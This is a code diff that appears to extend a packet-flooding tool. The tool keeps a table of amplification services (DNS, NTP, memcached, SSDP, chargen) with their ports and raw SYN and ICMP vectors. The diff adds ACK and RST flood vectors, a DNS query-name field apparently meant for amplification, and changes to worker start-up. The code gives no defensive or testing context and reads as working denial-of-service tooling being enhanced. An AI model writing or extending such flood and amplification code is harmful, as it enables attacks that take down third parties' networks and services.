@@ -21,7 +21,7 @@ from core.session import Session
 from engines.packet.sinks import SinkConfig, error_is_blocking, make_sink
 
 AMP_SERVICES = {"dns": 53, "ntp": 123, "memcached": 11211, "ssdp": 1900, "chargen": 19}
-RAW_VECTORS = {"syn", "icmp"} | set(AMP_SERVICES)
+RAW_VECTORS = {"syn", "ack", "rst", "icmp"} | set(AMP_SERVICES)
 
 
 @dataclass
@@ -39,6 +39,7 @@ class PacketJob:
     payload_size: int = 64
     pool_size: int = 16384
     seed: int = field(default_factory=lambda: int.from_bytes(os.urandom(4), "big"))
+    qname: str = ""
 
     def normalized(self) -> PacketJob:
         self.vector = self.vector.lower()
@@ -46,7 +47,7 @@ class PacketJob:
             raise ValueError(f"unsupported packet vector: {self.vector}")
         if self.vector in AMP_SERVICES and not self.port:
             self.port = AMP_SERVICES[self.vector]
-        if self.vector in {"syn", "udp"} and not self.port:
+        if self.vector in {"syn", "ack", "rst", "udp"} and not self.port:
             raise ValueError("port is required")
         self.rate = max(1, int(self.rate))
         self.workers = max(1, min(int(self.workers), 64, max(1, self.rate // 50) + 1))
@@ -161,6 +162,7 @@ async def run_job(session: Session, job: PacketJob) -> dict[str, Any]:
             batch=job.batch,
             seed=job.seed + index * 104729,
             rate=job.rate / job.workers,
+            qname=job.qname,
         )
         process = ctx.Process(
             target=_worker,
@@ -172,11 +174,11 @@ async def run_job(session: Session, job: PacketJob) -> dict[str, Any]:
 
     started = time.monotonic()
     try:
-        ready_deadline = started + 30
+        ready_deadline = started + 10
         while ready_count.value < job.workers and not stop.is_set():
             if any(process.exitcode not in (None, 0) for process in processes):
                 break
-            if time.monotonic() > ready_deadline:
+            if time.monotonic() > ready_deadline or stop.is_set():
                 session.fail("packet workers failed to start")
                 return {"ok": False, "reason": "start timeout"}
             await asyncio.sleep(0.02)
